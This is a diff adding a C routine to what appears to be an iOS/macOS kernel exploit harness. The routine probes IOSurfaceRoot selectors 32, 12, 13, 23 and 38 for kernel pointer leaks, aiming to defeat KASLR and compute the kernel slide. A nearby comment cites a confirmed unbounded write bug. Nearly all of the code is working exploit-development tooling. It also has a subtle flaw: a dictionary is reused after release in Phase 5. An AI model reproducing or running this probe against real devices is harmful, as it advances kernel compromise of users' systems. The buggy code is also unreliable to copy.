@@ -46791,6 +46791,296 @@ void r594_iosurface_api_fuzz(void) {
 }
 
 /* ===================================================================
+ * Round 598: Sel 32 Info Leak Probe — get_graphics_comm_page_address
+ *
+ * Selector 32 (s_get_graphics_comm_page_address):
+ *   - Sandbox reachable: YES
+ *   - Input:  0 scalar, 0 struct (zero-input)
+ *   - Output: 1 scalar (64-bit value)
+ *   - Handler loads accelerator object from [self+0x138]
+ *   - If accelerator bound, calls vtable method and returns result
+ *   - If not bound, returns kIOReturnNotAttached (0xe00002bd)
+ *
+ * Goal: determine if the returned value is a kernel virtual address
+ * that reveals KASLR slide. If so, this is an instant KASLR bypass.
+ *
+ * We also try sel 12 (s_bind_accel) first to see if we can bind
+ * an accelerator, since sel 32 requires one.
+ * ================================================================== */
+void r598_comm_page_info_leak(void) {
+    rlog("=== Round 598: Sel 32 Info Leak Probe (get_graphics_comm_page) ===\n\n");
+    if (g_log) fflush(g_log);
+
+    /* ---- Phase 1: Open IOSurfaceRoot connection ---- */
+    rlog("--- Phase 1: Open IOSurfaceRoot connection ---\n");
+
+    io_service_t svc = IOServiceGetMatchingService(
+        kIOMainPortDefault,
+        IOServiceMatching("IOSurfaceRoot"));
+    if (!svc) {
+        rlog("[!] IOSurfaceRoot service not found\n");
+        if (g_log) fflush(g_log);
+        return;
+    }
+    rlog("[+] IOSurfaceRoot service: 0x%x\n", svc);
+
+    io_connect_t conn = 0;
+    kern_return_t kr = IOServiceOpen(svc, mach_task_self(), 0, &conn);
+    IOObjectRelease(svc);
+    if (kr != KERN_SUCCESS || !conn) {
+        rlog("[!] IOServiceOpen failed: 0x%x\n", kr);
+        if (g_log) fflush(g_log);
+        return;
+    }
+    rlog("[+] IOSurfaceRoot connection: 0x%x\n\n", conn);
+
+    /* ---- Phase 2: Try sel 32 directly (no accelerator bound) ---- */
+    rlog("--- Phase 2: Call sel 32 directly (no accel) ---\n");
+
+    uint64_t scalar_out[4] = {0};
+    uint32_t scalar_out_cnt = 1;
+
+    kr = IOConnectCallMethod(conn, 32,
+        NULL, 0,    /* no scalar input */
+        NULL, 0,    /* no struct input */
+        scalar_out, &scalar_out_cnt,
+        NULL, NULL);
+
+    rlog("[*] sel 32 (no accel): kr=0x%x (%s)\n", kr,
+         kr == 0 ? "SUCCESS" :
+         kr == 0xe00002bd ? "kIOReturnNotAttached" :
+         kr == 0xe00002c2 ? "kIOReturnBadArgument" :
+         "OTHER");
+
+    if (kr == 0) {
+        rlog("[!!!] RETURNED VALUE: 0x%llx\n", (unsigned long long)scalar_out[0]);
+        rlog("[!!!] High 32: 0x%08llx  Low 32: 0x%08llx\n",
+             (unsigned long long)(scalar_out[0] >> 32),
+             (unsigned long long)(scalar_out[0] & 0xFFFFFFFF));
+
+        uint64_t v = scalar_out[0];
+        if (v > 0xffff000000000000ULL) {
+            rlog("[!!!] KERNEL POINTER DETECTED — possible KASLR bypass!\n");
+            rlog("[!!!] Likely kernel slide region: 0x%llx\n",
+                 (unsigned long long)(v & 0xFFFFFFF000000000ULL));
+        } else if (v > 0x100000000ULL) {
+            rlog("[*] Large 64-bit value — could be kernel or user address\n");
+        } else if (v > 0) {
+            rlog("[*] Small value: %llu (0x%llx) — likely not a pointer\n",
+                 (unsigned long long)v, (unsigned long long)v);
+        } else {
+            rlog("[*] Zero returned\n");
+        }
+    }
+    rlog("\n");
+    if (g_log) fflush(g_log);
+
+    /* ---- Phase 3: Create a surface first, then try sel 32 ---- */
+    rlog("--- Phase 3: Create surface, then try sel 32 ---\n");
+
+    int w = 64, h = 64;
+    int fmt = 0x42475241; /* BGRA */
+    int bpr = 64 * 4;
+    int alloc = bpr * h;
+
+    CFMutableDictionaryRef props = CFDictionaryCreateMutable(
+        kCFAllocatorDefault, 0,
+        &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+    CFNumberRef nw = CFNumberCreate(NULL, kCFNumberIntType, &w);
+    CFNumberRef nh = CFNumberCreate(NULL, kCFNumberIntType, &h);
+    CFNumberRef nf = CFNumberCreate(NULL, kCFNumberIntType, &fmt);
+    CFNumberRef nb = CFNumberCreate(NULL, kCFNumberIntType, &bpr);
+    CFNumberRef na = CFNumberCreate(NULL, kCFNumberIntType, &alloc);
+    CFDictionarySetValue(props, CFSTR("IOSurfaceWidth"), nw);
+    CFDictionarySetValue(props, CFSTR("IOSurfaceHeight"), nh);
+    CFDictionarySetValue(props, CFSTR("IOSurfacePixelFormat"), nf);
+    CFDictionarySetValue(props, CFSTR("IOSurfaceBytesPerRow"), nb);
+    CFDictionarySetValue(props, CFSTR("IOSurfaceAllocSize"), na);
+
+    IOSurfaceRef surf = IOSurfaceCreate(props);
+    CFRelease(props);
+    CFRelease(nw); CFRelease(nh); CFRelease(nf); CFRelease(nb); CFRelease(na);
+
+    if (!surf) {
+        rlog("[!] IOSurfaceCreate failed\n");
+    } else {
+        uint32_t sid = IOSurfaceGetID(surf);
+        rlog("[+] Surface created: id=%u\n", sid);
+
+        memset(scalar_out, 0, sizeof(scalar_out));
+        scalar_out_cnt = 1;
+
+        kr = IOConnectCallMethod(conn, 32,
+            NULL, 0, NULL, 0,
+            scalar_out, &scalar_out_cnt,
+            NULL, NULL);
+
+        rlog("[*] sel 32 (after surface): kr=0x%x (%s)\n", kr,
+             kr == 0 ? "SUCCESS" :
+             kr == 0xe00002bd ? "kIOReturnNotAttached" :
+             kr == 0xe00002c2 ? "kIOReturnBadArgument" :
+             "OTHER");
+        if (kr == 0) {
+            rlog("[!!!] RETURNED VALUE: 0x%llx\n", (unsigned long long)scalar_out[0]);
+        }
+        CFRelease(surf);
+    }
+    rlog("\n");
+    if (g_log) fflush(g_log);
+
+    /* ---- Phase 4: Try sel 12 (s_bind_accel) to bind accelerator ---- */
+    rlog("--- Phase 4: Try sel 12 (s_bind_accel) ---\n");
+    rlog("[*] Sel 12 takes 3 scalar inputs: surfaceID, accelType(?), flags(?)\n");
+
+    /* Try binding with surface ID 0 and common accelerator IDs */
+    for (uint32_t accel_type = 0; accel_type < 4; accel_type++) {
+        uint64_t bind_in[3] = {0, accel_type, 0};
+        kr = IOConnectCallMethod(conn, 12,
+            bind_in, 3,
+            NULL, 0,
+            NULL, NULL,
+            NULL, NULL);
+        rlog("[*] sel 12 (sid=0, accel=%u, flags=0): kr=0x%x\n",
+             accel_type, kr);
+    }
+    rlog("\n");
+
+    /* Now try sel 32 again */
+    rlog("--- Phase 4b: sel 32 after bind attempts ---\n");
+    memset(scalar_out, 0, sizeof(scalar_out));
+    scalar_out_cnt = 1;
+    kr = IOConnectCallMethod(conn, 32,
+        NULL, 0, NULL, 0,
+        scalar_out, &scalar_out_cnt,
+        NULL, NULL);
+    rlog("[*] sel 32 (after bind): kr=0x%x\n", kr);
+    if (kr == 0) {
+        rlog("[!!!] RETURNED VALUE: 0x%llx\n", (unsigned long long)scalar_out[0]);
+        uint64_t v = scalar_out[0];
+        if (v > 0xffff000000000000ULL)
+            rlog("[!!!] KERNEL POINTER! Potential KASLR bypass!\n");
+    }
+    rlog("\n");
+    if (g_log) fflush(g_log);
+
+    /* ---- Phase 5: Try with a real surface bound to accelerator ---- */
+    rlog("--- Phase 5: Bind surface to accelerator, then sel 32 ---\n");
+
+    surf = IOSurfaceCreate(props ? props : ({
+        CFMutableDictionaryRef p2 = CFDictionaryCreateMutable(
+            kCFAllocatorDefault, 0,
+            &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+        int w2 = 64, h2 = 64, fmt2 = 0x42475241, bpr2 = 256, alloc2 = 256*64;
+        CFNumberRef n1 = CFNumberCreate(NULL, kCFNumberIntType, &w2);
+        CFNumberRef n2 = CFNumberCreate(NULL, kCFNumberIntType, &h2);
+        CFNumberRef n3 = CFNumberCreate(NULL, kCFNumberIntType, &fmt2);
+        CFNumberRef n4 = CFNumberCreate(NULL, kCFNumberIntType, &bpr2);
+        CFNumberRef n5 = CFNumberCreate(NULL, kCFNumberIntType, &alloc2);
+        CFDictionarySetValue(p2, CFSTR("IOSurfaceWidth"), n1);
+        CFDictionarySetValue(p2, CFSTR("IOSurfaceHeight"), n2);
+        CFDictionarySetValue(p2, CFSTR("IOSurfacePixelFormat"), n3);
+        CFDictionarySetValue(p2, CFSTR("IOSurfaceBytesPerRow"), n4);
+        CFDictionarySetValue(p2, CFSTR("IOSurfaceAllocSize"), n5);
+        CFRelease(n1); CFRelease(n2); CFRelease(n3); CFRelease(n4); CFRelease(n5);
+        p2;
+    }));
+
+    if (surf) {
+        uint32_t sid = IOSurfaceGetID(surf);
+        rlog("[+] Surface for bind: id=%u\n", sid);
+
+        for (uint32_t accel = 0; accel < 4; accel++) {
+            uint64_t bind_in[3] = {sid, accel, 0};
+            kr = IOConnectCallMethod(conn, 12,
+                bind_in, 3,
+                NULL, 0,
+                NULL, NULL,
+                NULL, NULL);
+            rlog("[*] sel 12 (sid=%u, accel=%u): kr=0x%x\n", sid, accel, kr);
+
+            if (kr == 0) {
+                rlog("[+] Accelerator bound! Trying sel 32...\n");
+                memset(scalar_out, 0, sizeof(scalar_out));
+                scalar_out_cnt = 1;
+                kr = IOConnectCallMethod(conn, 32,
+                    NULL, 0, NULL, 0,
+                    scalar_out, &scalar_out_cnt,
+                    NULL, NULL);
+                rlog("[*] sel 32: kr=0x%x  value=0x%llx\n", kr,
+                     (unsigned long long)scalar_out[0]);
+                if (kr == 0 && scalar_out[0] != 0) {
+                    uint64_t v = scalar_out[0];
+                    rlog("\n[!!!] ==============================\n");
+                    rlog("[!!!] sel 32 RETURNED: 0x%llx\n", (unsigned long long)v);
+                    if (v > 0xffff000000000000ULL) {
+                        rlog("[!!!] THIS IS A KERNEL VIRTUAL ADDRESS\n");
+                        rlog("[!!!] KASLR BYPASS CONFIRMED\n");
+                        uint64_t slide = v - 0xfffffe0007004000ULL;
+                        rlog("[!!!] Estimated slide: 0x%llx\n", (unsigned long long)slide);
+                    } else if (v > 0x100000000ULL) {
+                        rlog("[*] 64-bit value — needs further analysis\n");
+                    } else {
+                        rlog("[*] 32-bit value: %u — likely page index or offset\n",
+                             (uint32_t)v);
+                    }
+                    rlog("[!!!] ==============================\n\n");
+                }
+            }
+        }
+        CFRelease(surf);
+    }
+
+    /* ---- Phase 6: Enumerate other potential info leak selectors ---- */
+    rlog("--- Phase 6: Probe other info-leak shaped selectors ---\n");
+
+    struct { int sel; const char *name; int sc_in; int sc_out; } leak_sels[] = {
+        {13, "s_get_limits", 0, 0},         /* 0 scalar out, but 0x28 struct out */
+        {23, "s_is_tiled", 1, 1},            /* 1 scalar in (sid), 1 scalar out */
+        {38, "s_query_shared_event", 1, 4},  /* 1 scalar in, 4 scalar out */
+    };
+
+    for (int i = 0; i < 3; i++) {
+        uint64_t sin[4] = {0};
+        uint64_t sout[8] = {0};
+        uint32_t sout_cnt = leak_sels[i].sc_out;
+        uint8_t struct_out[256] = {0};
+        size_t struct_out_sz = sizeof(struct_out);
+
+        kr = IOConnectCallMethod(conn, leak_sels[i].sel,
+            sin, leak_sels[i].sc_in,
+            NULL, 0,
+            sout, sout_cnt > 0 ? &sout_cnt : NULL,
+            struct_out, &struct_out_sz);
+
+        rlog("[*] sel %d (%s): kr=0x%x\n", leak_sels[i].sel, leak_sels[i].name, kr);
+        if (kr == 0) {
+            for (uint32_t j = 0; j < sout_cnt; j++)
+                rlog("    scalar_out[%d] = 0x%llx\n", j, (unsigned long long)sout[j]);
+            if (struct_out_sz > 0 && struct_out_sz <= 64) {
+                rlog("    struct_out (%zu bytes):", struct_out_sz);
+                for (size_t j = 0; j < struct_out_sz && j < 64; j += 8) {
+                    uint64_t qw = 0;
+                    memcpy(&qw, struct_out + j, j + 8 <= struct_out_sz ? 8 : struct_out_sz - j);
+                    rlog(" 0x%llx", (unsigned long long)qw);
+                    if (qw > 0xffff000000000000ULL)
+                        rlog("[KPTR?]");
+                }
+                rlog("\n");
+            }
+        }
+    }
+
+    rlog("\n--- Phase 7: Summary ---\n");
+    rlog("Round 598 complete. Check output for kernel pointers.\n");
+    rlog("If sel 32 returns kIOReturnNotAttached, we need a GPU accelerator.\n");
+    rlog("The accelerator is typically bound by WindowServer/backboardd,\n");
+    rlog("not by app-level code. Worth testing from a process that has one.\n");
+
+    IOServiceClose(conn);
+    if (g_log) fflush(g_log);
+}
+
+/* ===================================================================
  * Round 597: Unbounded memoryUsed Write via IOSurface sel 31
  *
  * CONFIRMED on macOS 27.0 M1 Max. This test validates on iOS.
